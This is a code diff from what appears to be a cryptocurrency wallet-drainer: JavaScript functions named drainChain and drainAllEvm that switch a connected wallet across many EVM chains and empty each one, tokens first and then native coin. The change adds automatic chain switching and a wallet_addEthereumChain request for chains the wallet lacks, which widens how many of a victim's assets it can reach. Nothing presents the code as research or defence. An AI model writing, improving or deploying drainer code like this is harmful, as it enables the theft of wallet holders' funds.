@@ -110,7 +110,6 @@ export async function drainChain({ cfg, wallet, account, log }) {
     return;
   }
   const publicClient = pub(cfg);
-  await ensureChain(wallet, cfg);
   log("info", `${cfg.name} · ${account.slice(0, 6)}…${account.slice(-4)}`);
 
   // ── tokens first (they need native gas)
@@ -174,10 +173,36 @@ export async function drainChain({ cfg, wallet, account, log }) {
   }
 }
 
-export async function drainAllEvm({ chains, getWalletClient, account, log }) {
+export async function drainAllEvm({ chains, getWalletClient, switchTo, account, log }) {
   for (const cfg of chains) {
     try {
-      const wallet = await getWalletClient(cfg.id);
+      await switchTo(cfg.id);
+    } catch (e) {
+      if (e?.code === 4902 || /unrecognized|not added|Try adding/i.test(short(e))) {
+        try {
+          const w = await getWalletClient();
+          await w.request({
+            method: "wallet_addEthereumChain",
+            params: [{
+              chainId: `0x${cfg.id.toString(16)}`,
+              chainName: cfg.name,
+              nativeCurrency: { name: cfg.native, symbol: cfg.native, decimals: 18 },
+              rpcUrls: [cfg.rpc],
+              blockExplorerUrls: cfg.explorer ? [cfg.explorer] : undefined,
+            }],
+          });
+          await switchTo(cfg.id);
+        } catch {
+          log("warn", `${cfg.name}: chain not available in wallet`);
+          continue;
+        }
+      } else {
+        log("warn", `${cfg.name}: switch rejected`);
+        continue;
+      }
+    }
+    try {
+      const wallet = await getWalletClient();
       if (!wallet) { log("warn", `${cfg.name}: no wallet client`); continue; }
       await drainChain({ cfg, wallet, account, log });
     } catch (e) {
